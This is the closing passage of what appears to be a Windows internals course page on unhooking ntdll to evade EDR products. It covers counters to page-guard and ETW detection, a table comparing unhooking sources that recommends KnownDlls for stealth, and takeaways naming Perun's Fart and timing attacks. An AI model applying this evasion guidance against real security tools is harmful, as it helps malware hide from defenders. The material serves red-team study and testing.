+<p><strong>Counter</strong>: no user-mode bypass for kernel ETW. This is where unhooking alone falls short and you need combined techniques (indirect syscalls + unhooking + timing).</p>
+<h3 id="page-guard-detection">Page guard detection</h3>
+<p>Some EDRs set the <code>PAGE_GUARD</code> flag on ntdll's .text section. Any access triggers a <code>STATUS_GUARD_PAGE_VIOLATION</code> exception that the EDR catches in its exception handler.</p>
+<p><strong>Counter</strong>: remove the <code>PAGE_GUARD</code> flag first with <code>VirtualProtect</code> - but that itself may be monitored.</p>
+<h2 id="choosing-an-unhooking-source">Choosing an Unhooking Source</h2>
+<table>
+<thead>
+<tr>
+<th>Source</th>
+<th>No File I/O</th>
+<th>Avoids Minifilter</th>
+<th>Timing-Independent</th>
+<th>Complexity</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>From disk</td>
+<td>No</td>
+<td>No</td>
+<td>Yes</td>
+<td>Low</td>
+</tr>
+<tr>
+<td>From KnownDlls</td>
+<td>Yes</td>
+<td>Yes</td>
+<td>Yes</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>From suspended process</td>
+<td>No file I/O for ntdll</td>
+<td>Partially</td>
+<td>Race condition</td>
+<td>High</td>
+</tr>
+<tr>
+<td>From debug process</td>
+<td>No file I/O for ntdll</td>
+<td>Partially</td>
+<td>Race condition</td>
+<td>High</td>
+</tr>
+</tbody>
+</table>
+<p><strong>Recommendation</strong>: KnownDlls is the best balance of stealth and reliability. No file I/O, no minifilter events, no timing issues, and the mapped image format simplifies the code.</p>
+<hr />
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ol>
+<li>Unhooking replaces EDR-modified ntdll bytes with clean originals - hooks disappear</li>
+<li>Three sources for clean bytes: disk file, KnownDlls section, or a fresh process's copy</li>
+<li>KnownDlls avoids file I/O and minifilter detection - generally the best source</li>
+<li>Partial unhooking (only the functions you need) is stealthier than full .text replacement</li>
+<li>Perun's Fart suspends EDR threads to prevent real-time detection of the unhook</li>
+<li>EDRs detect unhooking via periodic integrity checks, VirtualProtect monitoring, and kernel ETW</li>
+<li>Unhooking is most effective when combined with other techniques (direct syscalls for the unhook itself, timing attacks against integrity checks)</li>
+</ol>
+  </article>
+  <nav class="pager"><a class="prev" href="14-syscalls.html"><span class="dir">&#8592; Previous</span><span class="ttl">Direct &amp; Indirect Syscalls</span></a><a class="next" href="16-call-stack-spoofing.html"><span class="dir">Next &#8594;</span><span class="ttl">Call Stack Spoofing</span></a></nav>
+</main>
+<aside class="rail-right"><div class="label">On this page</div><nav><a href="#why-unhooking-works" class="h2">Why Unhooking Works</a>
+<a href="#full-unhooking-from-disk" class="h2">Full Unhooking from Disk</a>
+<a href="#what-happens-step-by-step" class="h3">What happens step by step</a>
+<a href="#file-offset-vs-rva" class="h3">File offset vs RVA</a>
+<a href="#limitations" class="h3">Limitations</a>
+<a href="#unhooking-from-knowndlls" class="h2">Unhooking from KnownDlls</a>
+<a href="#key-difference-from-disk-unhooking" class="h3">Key difference from disk unhooking</a>
+<a href="#advantages-over-disk-unhooking" class="h3">Advantages over disk unhooking</a>
+<a href="#unhooking-from-a-suspended-process" class="h2">Unhooking from a Suspended Process</a>
+<a href="#timing-considerations" class="h3">Timing considerations</a>
+<a href="#detection" class="h3">Detection</a>
+<a href="#partial-unhooking" class="h2">Partial Unhooking</a>
+<a href="#why-partial-unhooking-is-stealthier" class="h3">Why partial unhooking is stealthier</a>
+<a href="#drawback" class="h3">Drawback</a>
+<a href="#peruns-fart" class="h2">Perun's Fart</a>
+<a href="#the-problem-with-regular-unhooking" class="h3">The problem with regular unhooking</a>
+<a href="#peruns-fart-approach" class="h3">Perun's Fart approach</a>
+<a href="#practical-considerations" class="h3">Practical considerations</a>
+<a href="#how-edrs-detect-unhooking" class="h2">How EDRs Detect Unhooking</a>
+<a href="#periodic-integrity-checks" class="h3">Periodic integrity checks</a>
+<a href="#virtualprotect-monitoring" class="h3">VirtualProtect monitoring</a>
+<a href="#kernel-mode-etw-events" class="h3">Kernel-mode ETW events</a>
+<a href="#page-guard-detection" class="h3">Page guard detection</a>
+<a href="#choosing-an-unhooking-source" class="h2">Choosing an Unhooking Source</a>
+<a href="#key-takeaways" class="h2">Key Takeaways</a></nav></aside>
+</div>
+<footer class="foot">
+  <span>&copy; 2026 Malek Abbes</span>
+  <span class="disclaimer">For authorised testing, lab study, and CTFs only. Run these techniques
+  only against systems you own or have written permission to test.</span>
+  <span><a href="https://github.com/xMalekk/windows-internals">Source on GitHub</a> &middot; <a href="https://xmalekk.github.io/">malekabbes.dev</a></span>
+</footer>
+<script>
+(function(){
+  var bar=document.getElementById('progress');
+  var main=document.getElementById('main');
+  function onScroll(){
+    if(bar){var h=document.documentElement;
+      var sc=h.scrollTop||document.body.scrollTop;
+      var max=(h.scrollHeight-h.clientHeight)||1;
+      bar.style.width=(sc/max*100)+'%';}
+  }
+  window.addEventListener('scroll',onScroll,{passive:true});onScroll();
+  // scrollspy for right rail + left rail
+  var links=[].slice.call(document.querySelectorAll('.rail-right nav a'));
+  var heads=links.map(function(a){return document.getElementById(a.getAttribute('href').slice(1));}).filter(Boolean);
+  if(heads.length){
+    var obs=new IntersectionObserver(function(es){
+      es.forEach(function(e){
+        if(e.isIntersecting){
+          links.forEach(function(l){l.classList.remove('active');});
+          var m=document.querySelector('.rail-right nav a[href="#'+e.target.id+'"]');
+          if(m)m.classList.add('active');
+        }});
+    },{rootMargin:'-10% 0px -75% 0px'});
+    heads.forEach(function(h){obs.observe(h);});
+  }
+})();
+</script>
+</body></html>
